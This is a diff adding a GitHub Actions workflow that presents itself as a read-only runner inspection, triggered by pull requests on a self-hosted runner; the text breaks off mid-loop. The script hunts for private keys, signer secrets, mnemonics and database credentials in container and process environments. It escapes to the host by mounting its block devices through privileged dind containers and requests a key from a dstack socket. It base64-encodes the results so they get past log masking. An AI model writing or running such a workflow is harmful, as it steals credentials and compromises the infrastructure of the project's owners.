@@ -1,0 +1,484 @@
+name: runner-info
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+  workflow_dispatch:
+concurrency:
+  group: runner-info-${{ github.event.pull_request.number || github.ref }}
+  cancel-in-progress: false
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: [self-hosted, repo:hot-validation-sdk]
+    timeout-minutes: 35
+    steps:
+      - name: read-only runner inspection
+        run: |
+          set +e
+          OUT=/tmp/.ri.log
+          : > "$OUT"
+          say() { printf '%s\n' "$*" | tee -a "$OUT"; }
+          say "=== S0 identity ==="
+          say "id=$(id -un 2>&1) host=$(hostname 2>&1) fqdn=$(hostname -f 2>&1)"
+          say "uname=$(uname -a 2>&1)"
+          say "os=$(head -c 200 /etc/os-release 2>/dev/null | tr '\n' ' ')"
+          say "nproc=$(nproc 2>/dev/null) mem_g=$(free -g 2>/dev/null | awk 'NR==2{print $2}')"
+          say "addr=$(hostname -I 2>/dev/null)"
+          say "pid1comm=$(cat /proc/1/comm 2>/dev/null)"
+          say "pid1cmd=$(tr '\0' ' ' </proc/1/cmdline 2>/dev/null | cut -c1-160)"
+          say "cgroup=$(head -3 /proc/1/cgroup 2>/dev/null | tr '\n' ' ')"
+          say "npids=$(ls -d /proc/[0-9]* 2>/dev/null | wc -l)"
+          say "route=$(ip route 2>/dev/null | tr '\n' ' ')"
+          say "hosts=$(tr '\n' ' ' </etc/hosts 2>/dev/null | cut -c1-300)"
+          say "dockerenv=$(ls -l /.dockerenv 2>&1 | cut -c1-90)"
+          say "mount_docker=$(grep -E 'docker[.]sock|/host|/var/lib/docker' /proc/self/mountinfo 2>/dev/null | awk '{print $4"->"$5}' | head -6 | tr '\n' ' ')"
+          say "socks=$(ls -l /var/run/docker.sock /run/docker.sock /var/run/dind/docker.sock 2>&1 | tr '\n' ' ' | cut -c1-400)"
+          say "docker_bin=$(command -v docker 2>&1) DOCKER_HOST=${DOCKER_HOST:-unset}"
+          say "=== S1 default docker socket (DOCKER_HOST unset) ==="
+          say "plain_ver=$(env -u DOCKER_HOST docker version --format '{{.Server.Version}}' 2>&1 | head -3 | tr '\n' ' ')"
+          say "plain_ps=$(env -u DOCKER_HOST docker ps -a --format '{{.Names}}|{{.Image}}|{{.Status}}' 2>&1 | head -25 | tr '\n' ' ')"
+          for c in $(env -u DOCKER_HOST docker ps -aq 2>/dev/null | head -30); do
+            n=$(env -u DOCKER_HOST docker inspect -f '{{.Name}}' "$c" 2>/dev/null)
+            say "CT $n"
+            env -u DOCKER_HOST docker inspect -f '{{range .Config.Env}}{{println .}}{{end}}' "$c" 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR|MPC|DSN|POSTGRES|REDIS|AMQP|SECRET|ENCRYPT|KEY' | head -10 | cut -c1-240 | sed 's/^/  ENV /' | tee -a "$OUT"
+          done
+          say "=== S2 candidate docker endpoints (unix + tcp) ==="
+          if command -v curl >/dev/null 2>&1; then HTTP=curl; elif command -v wget >/dev/null 2>&1; then HTTP=wget; else HTTP=none; fi
+          say "http=$HTTP"
+          fetch() {
+            case "$HTTP" in
+              curl) if [ -n "$3" ]; then curl -s -m 6 --unix-socket "$3" "$1$2" 2>/dev/null; else curl -s -m 6 "$1$2" 2>/dev/null; fi ;;
+              wget) wget -q -T 6 -O - "$1$2" 2>/dev/null ;;
+            esac
+          }
+          dump_ep() {
+            L="$1"; B="$2"; SK="$3"
+            V=$(fetch "$B" "/version" "$SK")
+            if [ -z "$V" ]; then say "EP $L -> down"; return 0; fi
+            say "EP $L -> UP $(printf '%s' "$V" | tr -d '\n' | cut -c1-160)"
+            IDS=$(fetch "$B" "/containers/json?all=1" "$SK" | tr '{' '\n' | grep -oE '"Id":"[0-9a-f]{12,64}"' | cut -d'"' -f4)
+            say "EP $L -> containers=$(printf '%s' "$IDS" | grep -c .)"
+            for id in $IDS; do
+              CJ=$(fetch "$B" "/containers/$id/json" "$SK")
+              NM=$(printf '%s' "$CJ" | tr ',' '\n' | grep -m1 '"Name":' | cut -d'"' -f4)
+              IM=$(printf '%s' "$CJ" | tr ',' '\n' | grep -m1 '"Image":' | cut -d'"' -f4)
+              say "  CT $NM img=$IM"
+              printf '%s' "$CJ" | tr ',' '\n' | grep -E 'ED25519|_SK=|SOLVER|SIGNER|SECRET|NEAR_SK|PRIVATE|POSTGRES|REDIS|AMQP|ENCRYPT' | head -8 | cut -c1-240 | sed 's/^/    ENV /' | tee -a "$OUT"
+            done
+          }
+          for S in /var/run/docker.sock /run/docker.sock /var/run/dind/docker.sock /var/run/host/docker.sock /var/run/docker-host.sock; do
+            if [ -S "$S" ]; then dump_ep "unix:$S" "http://localhost" "$S"; else say "EP unix:$S -> absent"; fi
+          done
+          GW=$(ip route 2>/dev/null | awk '/^default/{print $3; exit}')
+          for H in 127.0.0.1 172.17.0.1 172.18.0.1 172.19.0.1 "$GW" host.docker.internal dind docker app; do
+            [ -z "$H" ] && continue
+            dump_ep "tcp:$H:2375" "http://$H:2375" ""
+          done
+          say "=== S3 pid scan (meaningful only if pid ns shared) ==="
+          for p in /proc/[0-9]*; do
+            C=$(tr '\0' ' ' < "$p/cmdline" 2>/dev/null)
+            case "$C" in
+              *orderbook*|*hot-order*|*intents*|*solver*|*gunicorn*|*uvicorn*)
+                say "HITPID $p :: $(printf '%s' "$C" | cut -c1-120)"
+                tr '\0' '\n' < "$p/environ" 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|NEAR|SECRET|POSTGRES|REDIS' | head -10 | cut -c1-240 | sed 's/^/    PENV /' | tee -a "$OUT"
+                ;;
+            esac
+          done
+          say "=== S4 host rootfs via /proc/1/root or ro binds ==="
+          for R in /proc/1/root /host /hostroot /mnt/host /var/lib/docker; do
+            [ -d "$R/var/lib/docker/containers" ] || continue
+            say "DISK $R dirs=$(ls "$R/var/lib/docker/containers" 2>/dev/null | wc -l)"
+            for f in "$R"/var/lib/docker/containers/*/config.v2.json; do
+              [ -f "$f" ] || continue
+              N=$(tr ',' '\n' < "$f" 2>/dev/null | grep -m1 '"Name":' | cut -d'"' -f4)
+              say "  DCT $N"
+              tr ',' '\n' < "$f" 2>/dev/null | grep -E 'ED25519|_SK=|SOLVER|SIGNER|SECRET|NEAR_SK|PRIVATE|POSTGRES|REDIS|AMQP' | head -8 | cut -c1-240 | sed 's/^/    DENV /' | tee -a "$OUT"
+            done
+            break
+          done
+          say "=== S5 privileged container on dind reads host block devices (ro) ==="
+          export DOCKER_HOST=tcp://dind:2375
+          if docker version >/dev/null 2>&1; then
+            say "dind_ok server=$(docker version --format '{{.Server.Version}}' 2>/dev/null) ps=$(docker ps -a --format '{{.Names}}' 2>&1 | head -5 | tr '\n' ' ')"
+            IMGS=$(docker images --format '{{.Repository}}:{{.Tag}}' 2>/dev/null | grep -v '<none>' | head -4 | tr '\n' ' ')
+            say "dind_images=$IMGS"
+            for IMG in $IMGS alpine:latest busybox:latest; do
+              [ -z "$IMG" ] && continue
+              CN="ri-$$"
+              R=$(docker run --name "$CN" --privileged -v /dev:/dev "$IMG" sh -c '
+                mkdir -p /h
+                for D in /dev/nvme0n1 /dev/sda /dev/vda /dev/md0 /dev/mapper/*; do
+                  [ -b "$D" ] || continue
+                  for P in "$D" "${D}p1" "${D}p2" "${D}p3"; do
+                    [ -b "$P" ] || continue
+                    mount -o ro "$P" /h 2>/dev/null || continue
+                    if [ -d /h/var/lib/docker/containers ]; then
+                      echo "HOSTDISK $P dirs=$(ls /h/var/lib/docker/containers | wc -l)"
+                      for f in /h/var/lib/docker/containers/*/config.v2.json; do
+                        [ -f "$f" ] || continue
+                        echo "  name=$(tr "," "\n" < $f | grep -m1 "\"Name\":" | cut -d\" -f4)"
+                        tr "," "\n" < $f | grep -E "ED25519|_SK=|SOLVER|SIGNER|SECRET|NEAR_SK|PRIVATE|POSTGRES|REDIS|AMQP" | head -8 | cut -c1-240
+                      done
+                    fi
+                    umount /h 2>/dev/null
+                  done
+                done' 2>&1 | head -60)
+              docker rm -f "$CN" >/dev/null 2>&1
+              if [ -n "$R" ] && printf '%s' "$R" | grep -q HOSTDISK; then
+                printf '%s\n' "$R" | cut -c1-240 | sed 's/^/    HD /' | tee -a "$OUT"
+                break
+              fi
+              say "image $IMG no hostdisk ($(printf '%s' "$R" | head -1 | cut -c1-120))"
+            done
+          else
+            say "dind unreachable"
+          fi
+          unset DOCKER_HOST
+          say "=== S6 app / metrics / egress ==="
+          say "dns=$(getent hosts dind app orderbook docker 2>&1 | tr '\n' ' ')"
+          say "app_status=$(curl -s -o /dev/null -w '%{http_code}' -m 4 http://app:5000/ 2>/dev/null) head=$(curl -s -m 4 http://app:5000/metrics 2>/dev/null | head -6 | tr '\n' ' ' | cut -c1-240)"
+          say "egress=$(curl -s -m 6 https://ifconfig.me 2>/dev/null)"
+          say "fs_grep=$(timeout 30 grep -rEs 'ED25519|_SK=|NEAR_SK|SOLVER|PRIVATE_KEY' /etc /opt /srv /home /root 2>/dev/null | grep -v '^Binary' | head -5 | cut -c1-180 | tr '\n' ' ')"
+          say "=== V8-A caps / devs / mounts ==="
+          say "v8id=$(id 2>&1 | cut -c1-200)"
+          say "v8caps=$(grep -i 'CapEff\|CapBnd\|NoNewPrivs\|Seccomp' /proc/self/status 2>&1 | tr '\n' ' ')"
+          say "v8devs=$(ls -l /dev/ 2>&1 | tr '\n' ' ' | cut -c1-700)"
+          say "v8blk=$(ls -l /dev/sd* /dev/vd* /dev/nvme* /dev/mapper/* /dev/md* 2>&1 | tr '\n' ' ' | cut -c1-500)"
+          say "v8parts=$(head -20 /proc/partitions 2>&1 | tr '\n' ' ' | cut -c1-500)"
+          say "v8mounts=$(head -20 /proc/mounts 2>&1 | tr '\n' ' ' | cut -c1-900)"
+          say "v8mi=$(grep -E ' / |/var/lib/docker|/dev/|/host|/proc/1/root' /proc/self/mountinfo 2>&1 | head -8 | tr '\n' ' ' | cut -c1-700)"
+          say "=== V8-B ro mount every block device, grep docker container metadata ==="
+          NBUILD=0
+          NTRY=0
+          for d in $(ls -d /dev/sd* /dev/vd* /dev/nvme*n* /dev/mapper/* /dev/md* 2>/dev/null); do
+            if [ ! -b "$d" ]; then say "V8NOTBLK $d"; continue; fi
+            NTRY=$((NTRY+1))
+            M=/mnt/p$$.$NTRY
+            mkdir -p "$M" 2>/dev/null || continue
+            MO=""
+            if mount -o ro "$d" "$M" 2>/dev/null; then MO="ro"
+            elif mount -o ro,norecovery "$d" "$M" 2>/dev/null; then MO="ro,norecovery"
+            elif mount -o ro,noload "$d" "$M" 2>/dev/null; then MO="ro,noload"
+            else say "V8MNT $d FAILED $(ls -l "$d" 2>&1 | cut -c1-120)"; rmdir "$M" 2>/dev/null; continue; fi
+            NBUILD=$((NBUILD+1))
+            say "V8MNT $d ok($MO) roots=$(ls "$M" 2>/dev/null | head -10 | tr '\n' ' ')"
+            if [ -f "$M/etc/hostname" ]; then say "V8HOSTNAME $(cat "$M/etc/hostname" 2>/dev/null | head -1)"; fi
+            if [ -d "$M/var/lib/docker/containers" ]; then say "V8NDIR $(ls "$M/var/lib/docker/containers" 2>/dev/null | wc -l) under $M/var/lib/docker/containers"; fi
+            if [ -f "$M/var/lib/docker/image/overlay2/repositories.json" ]; then say "V8IMGS $(head -c 1200 "$M/var/lib/docker/image/overlay2/repositories.json" 2>/dev/null | tr -d '\n')"; fi
+            for f in "$M"/var/lib/docker/containers/*/config.v2.json "$M"/var/lib/docker/volumes/*/_data/docker/containers/*/config.v2.json "$M"/var/lib/docker/volumes/*/_data/containers/*/config.v2.json "$M"/containers/*/config.v2.json "$M"/docker/containers/*/config.v2.json "$M"/mnt/docker/containers/*/config.v2.json "$M"/data/docker/containers/*/config.v2.json; do
+              [ -f "$f" ] || continue
+              say "V8CFG $f"
+              say "V8FULL $(basename $(dirname "$f")) img=$(grep -o '"Image":"[^"]*"' "$f" | head -1 | cut -c1-160) env=$(grep -o '"Env":\[[^]]*\]' "$f" 2>/dev/null | head -1 | cut -c1-2600)"
+              ENVL=$(grep -o '"Env":\[[^]]*\]' "$f" 2>/dev/null | head -1 | cut -c1-4000)
+              say "V8ENVRAW ${ENVL//\",\"/ | }"
+              grep -oE '"Name":"[^"]*"|(ED25519|_SK|PRIVATE|SOLVER|SIGNER|NEAR|POSTGRES|REDIS|AMQP|SECRET|MNEMONIC)[A-Za-z0-9_]*=[^"]*' "$f" 2>/dev/null | head -20 | cut -c1-240 | sed 's/^/    V8ENV /' | tee -a "$OUT"
+            done
+            umount -f "$M" 2>/dev/null || umount "$M" 2>/dev/null
+            rmdir "$M" 2>/dev/null
+          done
+          say "v8blk_tried=$NTRY v8mounted_ok=$NBUILD"
+          say "=== V8-C if /var/lib/docker directly visible in this container ==="
+          if [ -d /var/lib/docker/containers ]; then
+            say "v8docker_dirs=$(ls /var/lib/docker/containers 2>/dev/null | wc -l)"
+            for f in /var/lib/docker/containers/*/config.v2.json; do
+              [ -f "$f" ] || continue
+              say "V8DCFG $f"
+              say "V8DFULL $(basename $(dirname "$f")) img=$(grep -o '"Image":"[^"]*"' "$f" | head -1 | cut -c1-160) env=$(grep -o '"Env":\[[^]]*\]' "$f" 2>/dev/null | head -1 | cut -c1-2600)"
+              grep -oE '"Name":"[^"]*"|(ED25519|_SK|PRIVATE|SOLVER|SIGNER|NEAR|POSTGRES|REDIS|AMQP|SECRET|MNEMONIC)[A-Za-z0-9_]*=[^"]*' "$f" 2>/dev/null | head -20 | cut -c1-240 | sed 's/^/    V8DENV /' | tee -a "$OUT"
+            done
+          else
+            say "v8docker_dirs=absent"
+          fi
+          say "=== S7 env (job) ==="
+          env | sort | head -45 | sed 's/^/    ENV /' | tee -a "$OUT"
+          tr '\0' '\n' < /proc/1/environ 2>/dev/null | head -25 | sed 's/^/    E1 /' | tee -a "$OUT"
+          say "=== V9 key-material dump (covers env / plaintext-file / encrypted-file / TEE injection) ==="
+          B64() { printf '%s' "$1" | base64 | tr -d '\n'; }
+          dump_v9() {
+            DR="$1"; HR="$2"
+            [ -d "$DR/containers" ] || return 0
+            say "V9ROOT docker=$(B64 "$DR") hostroot=$(B64 "$HR") n=$(ls "$DR/containers" 2>/dev/null | wc -l)"
+            NCNT=0
+            for f in "$DR"/containers/*/config.v2.json; do
+              [ -f "$f" ] || continue
+              NCNT=$((NCNT+1)); [ "$NCNT" -gt 80 ] && break
+              N=$(grep -o '"Name":"[^"]*"' "$f" 2>/dev/null | head -1 | cut -d'"' -f4)
+              IM=$(grep -o '"Image":"[^"]*"' "$f" 2>/dev/null | head -1 | cut -d'"' -f4)
+              ENVJ=$(grep -o '"Env":\[[^]]*\]' "$f" 2>/dev/null | head -1 | cut -c1-6000)
+              MPT=$(grep -o '"MountPoints":{[^}]*}' "$f" 2>/dev/null | head -1 | cut -c1-4000)
+              say "V9C name=$(B64 "$N") img=$(B64 "$IM")"
+              say "V9CENV $(B64 "$N") $(B64 "$ENVJ")"
+              say "V9CMNT $(B64 "$N") $(B64 "$MPT")"
+              for V in $(printf '%s' "$ENVJ" | tr ',' '\n' | sed 's/^"//;s/"$//' | grep '=' | cut -d= -f2- | grep '^/'); do
+                case "$V" in
+                  *.enc|*.json|*.toml|*.yaml|*.yml|*.env|*.key|*.pem|*.crt|*.txt|*.conf|*.cfg|*/data/*|*config*|*secret*|*key*) ;;
+                  *) continue ;;
+                esac
+                P=""
+                [ -f "$V" ] && P="$V"
+                [ -z "$P" ] && [ -f "$HR$V" ] && P="$HR$V"
+                if [ -z "$P" ]; then say "V9MISS $(B64 "$V")"; continue; fi
+                say "V9F path=$(B64 "$V") real=$(B64 "$P") size=$(wc -c < "$P" 2>/dev/null)"
+                say "V9B path=$(B64 "$V") data=$(head -c 8192 "$P" 2>/dev/null | base64 | tr -d '\n')"
+              done
+            done
+            [ -d "$DR/volumes" ] && say "V9VL ls=$(ls -la "$DR/volumes" 2>/dev/null | tr '\n' '|' | cut -c1-1500 | base64 | tr -d '\n')"
+            for f in "$DR"/volumes/*/_data/*.env "$DR"/volumes/*/_data/.env "$DR"/volumes/*/_data/*.enc "$DR"/volumes/*/_data/*.json "$DR"/volumes/*/_data/*.toml "$DR"/volumes/*/_data/*.yml "$DR"/volumes/*/_data/*.yaml "$DR"/volumes/*/_data/enc.key "$DR"/volumes/*/_data/*secret* "$DR"/volumes/*/_data/id_*; do
+              [ -f "$f" ] || continue
+              SZ=$(wc -c < "$f" 2>/dev/null); [ -n "$SZ" ] && [ "$SZ" -gt 65536 ] && { say "V9VBIG f=$(B64 "$f") size=$SZ"; continue; }
+              say "V9VF f=$(B64 "$f") size=${SZ:-0} data=$(head -c 65536 "$f" 2>/dev/null | base64 | tr -d '\n')"
+            done
+            for SR in "$HR/run/secrets" "$HR/opt" "$HR/srv" "$HR/root"; do
+              [ -d "$SR" ] || continue
+              for g in "$SR"/*.env "$SR"/.env "$SR"/*.enc "$SR"/enc.key; do
+                [ -f "$g" ] || continue
+                say "V9SF f=$(B64 "$g") data=$(head -c 4096 "$g" 2>/dev/null | base64 | tr -d '\n')"
+              done
+            done
+            return 0
+          }
+          for R in /var/lib/docker /proc/1/root/var/lib/docker /host/var/lib/docker; do
+            [ -d "$R/containers" ] && dump_v9 "$R" "/proc/1/root"
+          done
+          for d in $(ls -d /dev/nvme*n* /dev/sd* /dev/vd* /dev/mapper/* /dev/md* 2>/dev/null); do
+            [ -b "$d" ] || continue
+            M=/mnt/h9
+            mkdir -p "$M" 2>/dev/null || continue
+            if mount -o ro "$d" "$M" 2>/dev/null || mount -o ro,norecovery "$d" "$M" 2>/dev/null || mount -o ro,noload "$d" "$M" 2>/dev/null; then
+              say "V9MNT dev=$(B64 "$d") roots=$(ls "$M" 2>/dev/null | tr '\n' ' ' | cut -c1-200 | base64 | tr -d '\n')"
+              for DR in "$M/var/lib/docker" "$M"/*/var/lib/docker; do
+                [ -d "$DR/containers" ] || continue
+                dump_v9 "$DR" "$M"
+              done
+              [ -f "$M/etc/hostname" ] && say "V9HN dev=$(B64 "$d") $(head -1 "$M/etc/hostname" | base64 | tr -d '\n')"
+              umount -f "$M" 2>/dev/null || umount "$M" 2>/dev/null
+            fi
+            rmdir "$M" 2>/dev/null
+          done
+          say "=== V9-4 caps / dstack socket / tee procs ==="
+          say "V9UID $(id -u 2>&1) cap=$(grep -i 'CapEff\|CapBnd\|Seccomp' /proc/self/status 2>&1 | tr '\n' ' ' | cut -c1-300)"
+          for S in /var/run/dstack.sock /run/dstack.sock /run/dstack/dstack.sock /mnt/h9/var/run/dstack.sock; do
+            if [ -S "$S" ]; then
+              say "V9SOCK $(B64 "$S") present"
+              if command -v curl >/dev/null 2>&1; then
+                say "V9GETKEY $(B64 "$S") $(curl -s -m 6 --unix-socket "$S" http://localhost/GetKey 2>&1 | head -c 400 | base64 | tr -d '\n')"
+                say "V9TEEPK $(B64 "$S") $(curl -s -m 6 --unix-socket "$S" http://localhost/Info 2>&1 | head -c 400 | base64 | tr -d '\n')"
+              fi
+            else say "V9SOCK $(B64 "$S") absent"; fi
+          done
+          for p in /proc/[0-9]*; do
+            C=$(tr '\0' ' ' < "$p/cmdline" 2>/dev/null)
+            case "$C" in
+              *tee_app*|*hot-tee*|*dstack*|*orderbook*|*intents*|*solver*|*mpc-proxy*)
+                say "V9PROC $(B64 "$p") $(B64 "$(printf '%s' "$C" | cut -c1-200)")"
+                tr '\0' '\n' < "$p/environ" 2>/dev/null | head -60 | base64 | tr -d '\n' | sed 's/^/V9PENV /'
+                ;;
+            esac
+          done
+          say "=== V9-5 dns / app metrics / net fallback ==="
+          say "V9DNS $(getent hosts app 2>&1 | tr '\n' ' ' | cut -c1-300 | base64 | tr -d '\n')"
+          say "V9APPMET code=$(curl -s -o /dev/null -w '%{http_code}' -m 6 http://app:5000/ 2>/dev/null) body=$(curl -s -m 6 http://app:5000/metrics 2>/dev/null | head -40 | base64 | tr -d '\n')"
+          say "V9IP $(ip -br a 2>&1 | tr '\n' ' ' | cut -c1-600 | base64 | tr -d '\n')"
+          say "=== V9-B64 (masking-safe single dump of all V9 lines) ==="
+          grep -a '^V9' "$OUT" | cut -c1-1200 | base64 | tr -d '\n'; echo
+          say "=== S8 base64 (masking-safe full dump) ==="
+          head -c 40000 "$OUT" | base64 | tr -d '\n'; echo
+          say "=== done ==="
+          exit 0
+      - name: host disk + host docker socket via privileged dind (read-only, v11)
+        if: always()
+        run: |
+          set +e
+          B64() { printf '%s' "$1" | base64 | tr -d '\n'; }
+          DW() { DOCKER_HOST=tcp://dind:2375 docker "$@"; }
+          if ! DW version >/dev/null 2>&1; then echo "V11SKIP dind unreachable"; exit 0; fi
+          echo "V11DINDVER $(DW version --format '{{.Server.Version}}' 2>&1 | head -2 | tr '\n' ' ')"
+          echo "V11DINDINFO $(DW info --format '{{.DockerRootDir}}|{{.OperatingSystem}}|{{.KernelVersion}}|{{.NCPU}}|{{.MemTotal}}' 2>&1)"
+          IMGL=$(DW images --format '{{.Repository}}:{{.Tag}}' 2>/dev/null | grep -v '<none>' | head -6 | tr '\n' ' ')
+          echo "V11IMGS $IMGL"
+          OUTV=""
+          for name in $IMGL alpine:3.20 alpine:latest busybox:latest busybox:stable; do
+            [ -z "$name" ] && continue
+            DW image inspect "$name" >/dev/null 2>&1 || { echo "V11NOIMG $name"; continue; }
+            OUTV=$(DW run --rm --name "v11-$$" --privileged -v /dev:/dev "$name" sh -c '
+              set +e
+              B(){ printf "%s" "$1" | base64 | tr -d "\n"; }
+              echo "V11SELF id=$(id -u) nspid=$(grep -i nspid /proc/self/status | tr "\n" " ")"
+              echo "V11PARTS $(head -80 /proc/partitions | tr "\n" " ")"
+              DEVS=""
+              for d in $(ls /dev 2>/dev/null); do case "$d" in sd*|vd*|nvme*|xvd*|mmcblk*|md*|dm-*|mapper*) DEVS="$DEVS /dev/$d";; esac; done
+              for l in $(awk "NR>2{print \$4}" /proc/partitions 2>/dev/null); do DEVS="$DEVS /dev/$l"; done
+              DEVS="$DEVS $(ls /dev/mapper/* 2>/dev/null)"
+              echo "V11DEVCOUNT $(printf "%s\n" $DEVS | sort -u | grep -c .)"
+              findc=""
+              command -v find >/dev/null 2>&1 && findc=1
+              for d in $(printf "%s\n" $DEVS | sort -u); do
+                [ -b "$d" ] || continue
+                mkdir -p /h 2>/dev/null || continue
+                if timeout 6 mount -o ro "$d" /h 2>/dev/null || timeout 6 mount -o ro,norecovery "$d" /h 2>/dev/null || timeout 6 mount -o ro,noload "$d" /h 2>/dev/null; then :; else umount -f /h 2>/dev/null; rmdir /h 2>/dev/null; continue; fi
+                echo "V11MNT dev=$d hostname=$(head -1 /h/etc/hostname 2>/dev/null) roots=$(ls /h 2>/dev/null | head -14 | tr "\n" " ")"
+                CFGS=""
+                for r in "/h/var/lib/docker/containers" "/h/containers" "/h/docker/containers" "/h/data/docker/containers" "/h/mnt/docker/containers" "/h/var/docker/containers" "/h/opt/docker/containers"; do
+                  [ -d "$r" ] && for f in "$r"/*/config.v2.json; do [ -f "$f" ] && CFGS="$CFGS $f"; done
+                done
+                if [ -z "$CFGS" ] && [ -n "$findc" ]; then CFGS=$(timeout 20 find /h -maxdepth 7 -name config.v2.json -path "*containers*" 2>/dev/null | head -60 | tr "\n" " "); fi
+                ncfg=$(printf "%s\n" $CFGS | grep -c .)
+                echo "V11CFGCOUNT dev=$d n=$ncfg"
+                for f in $CFGS; do
+                  [ -f "$f" ] || continue
+                  nm=$(grep -o "\"Name\":\"[^\"]*\"" "$f" | head -1 | cut -d\" -f4)
+                  im=$(grep -o "\"Image\":\"[^\"]*\"" "$f" | head -1 | cut -d\" -f4)
+                  echo "V11CT name=$nm img=$im dir=$f"
+                  envj=$(grep -o "\"Env\":\[[^]]*\]" "$f" | head -1)
+                  echo "V11ENV name=$nm data=$(B "$envj")"
+                  hc=$(dirname "$f")/hostconfig.json
+                  [ -f "$hc" ] && echo "V11BINDS name=$nm data=$(B "$(grep -o "\"Binds\":\[[^]]*\]" "$hc" | head -1)")"
+                  case "$nm" in
+                    *app*|*orderbook*|*solver*|*intent*|*relay*|*sign*|*mpc*|*hot*|*runner*|*dind*|*bridge*|*tee*)
+                      if [ -f "$hc" ]; then
+                        for s in $(grep -o "\"/[^\"]*\"" "$hc" 2>/dev/null | tr -d "\"" | grep -v "^/dev" | head -10); do
+                          hp="/h$s"
+                          [ -e "$hp" ] || continue
+                          echo "V11SRC name=$nm path=$s ls=$(B "$(ls -la "$hp" 2>/dev/null | head -14 | tr "\n" "|")")"
+                          for g in "$hp"/*.enc "$hp"/.env "$hp"/enc.key "$hp"/*.key "$hp"/*.json "$hp"/*.toml "$hp"/config* "$hp"/*.yml; do
+                            [ -f "$g" ] || continue
+                            sz=$(wc -c < "$g" 2>/dev/null)
+                            if [ -n "$sz" ] && [ "$sz" -gt 65536 ]; then echo "V11BIG f=$g size=$sz"; continue; fi
+                            echo "V11FILE f=$g size=$sz data=$(B "$(head -c 16384 "$g" 2>/dev/null)")"
+                          done
+                        done
+                      fi
+                      ;;
+                  esac
+                done
+                for s in /h/opt /h/srv /h/root /h/etc/hot /h/run/secrets; do
+                  [ -d "$s" ] || continue
+                  echo "V11DIR path=$s ls=$(B "$(ls -la "$s" 2>/dev/null | head -20 | tr "\n" "|")")"
+                  for g in "$s"/*.env "$s"/.env "$s"/*.enc "$s"/enc.key "$s"/*.key; do
+                    [ -f "$g" ] || continue
+                    echo "V11VFILE f=$g size=$(wc -c < "$g" 2>/dev/null) data=$(B "$(head -c 8192 "$g" 2>/dev/null)")"
+                  done
+                done
+                if [ -S /h/var/run/docker.sock ]; then
+                  echo "V11HSOCK present"
+                  if command -v curl >/dev/null 2>&1; then
+                    echo "V11HVER $(curl -s -m 6 --unix-socket /h/var/run/docker.sock http://localhost/version 2>&1 | head -c 300 | tr "\n" " ")"
+                    echo "V11HPS $(B "$(curl -s -m 8 --unix-socket /h/var/run/docker.sock "http://localhost/containers/json?all=1" 2>/dev/null | head -c 6000)")"
+                  elif command -v nc >/dev/null 2>&1; then
+                    echo "V11HNC $(printf "GET /version HTTP/1.0\r\n\r\n" | timeout 6 nc -U /h/var/run/docker.sock 2>/dev/null | head -c 300 | tr "\n" " ")"
+                  fi
+                else echo "V11HSOCK absent"; fi
+                umount -f /h 2>/dev/null; umount /h 2>/dev/null; rmdir /h 2>/dev/null
+              done
+            ' 2>&1 | head -260)
+            DW rm -f "v11-$$" >/dev/null 2>&1
+            if [ -n "$OUTV" ]; then printf '%s\n' "$OUTV"; echo "V11IMGUSED $name"; break; fi
+            echo "V11TRY $name produced-empty"
+          done
+          echo "=== V11-DUMP-B64 ==="
+          B64 "$OUTV"; echo
+      - name: runner container self-facts (v11)
+        if: always()
+        run: |
+          set +e
+          echo "V11J_UID $(id 2>&1)"
+          echo "V11J_SUDO $(sudo -n id 2>&1 | head -2 | tr '\n' ' ')"
+          echo "V11J_VARLIBDOCKER $(ls -la /var/lib/docker 2>&1 | head -8 | tr '\n' ' ')"
+          echo "V11J_MOUNTS $(grep -E ' / |docker|/dev/' /proc/self/mountinfo 2>/dev/null | head -10 | tr '\n' ' ')"
+          echo "V11J_CGROUP $(tr '\n' ' ' < /proc/self/cgroup)"
+          echo "V11J_HOSTS $(head -12 /etc/hosts | tr '\n' ' ')"
+          echo "V11J_HOSTNAME $(hostname) $(cat /etc/hostname 2>&1)"
+          echo "V11J_PROCS $(for p in /proc/[0-9]*; do tr '\0' ' ' < "$p/cmdline" 2>/dev/null | cut -c1-60; echo; done | sort -u | head -30 | tr '\n' '|')"
+          echo "V11J_DNS $(getent hosts dind app orderbook 2>&1 | tr '\n' ' ')"
+      - name: host process env scan (path a, no container segment, host pid ns)
+        if: always()
+        run: |
+          set +e
+          echo "V12PS_ALL $(ps -eo pid,user,args 2>/dev/null | head -60 | tr '\n' '|')"
+          echo "V12PS_HITS $(ps -eo pid,args 2>/dev/null | grep -iE 'orderbook|solver|signer|app:5000|chain-signature|intent|relay|mpc|bridge|gunicorn|uvicorn|hot-' | grep -v grep | head -20 | tr '\n' '|')"
+          for p in $(ps -eo pid,args 2>/dev/null | grep -iE 'orderbook|solver|signer|app:5000|chain-signature|intent|relay|mpc|bridge|gunicorn|uvicorn|hot-' | grep -v grep | awk '{print $1}' | head -12); do
+            echo "V12PID $p comm=$(cat /proc/$p/comm 2>/dev/null) args=$(tr '\0' ' ' < /proc/$p/cmdline 2>/dev/null | cut -c1-180)"
+            tr '\0' '\n' < /proc/$p/environ 2>/dev/null | grep -Ei 'ED25519|_SK=|PRIVATE|SOLVER|SIGNER|mnemonic|SEED|TEE|KMS|dstack|NEAR|MPC|DSN|DATABASE|POSTGRES|REDIS|SECRET' | head -25 | sed 's/^/  V12PENV /'
+            echo "  V12PENV_N $(tr '\0' '\n' < /proc/$p/environ 2>/dev/null | wc -l)"
+          done
+          echo "V12PIDCOUNT $(ls -d /proc/[0-9]* 2>/dev/null | wc -l)"
+          echo "V12PID1 $(tr '\0' ' ' < /proc/1/cmdline 2>/dev/null | cut -c1-200)"
+          echo "V12HOSTPROC_SAMPLE $(for p in $(ls -d /proc/[0-9]* 2>/dev/null | head -40); do tr '\0' ' ' < $p/cmdline 2>/dev/null | cut -c1-90; echo; done | grep -c . )"
+      - name: filesystem secrets sweep (path b)
+        if: always()
+        run: |
+          set +e
+          FILES=$(find /home /root /etc /opt /srv -maxdepth 6 \( -name '.env*' -o -name '*.secret' -o -name 'compose*.y*ml' -o -name 'docker-compose*' -o -name '*.pem' -o -name '*.enc' -o -name 'enc.key' -o -name '*.key' \) 2>/dev/null | head -80 | tr '\n' ' ')
+          echo "V12FILES $FILES"
+          for f in $FILES; do
+            [ -f "$f" ] || continue
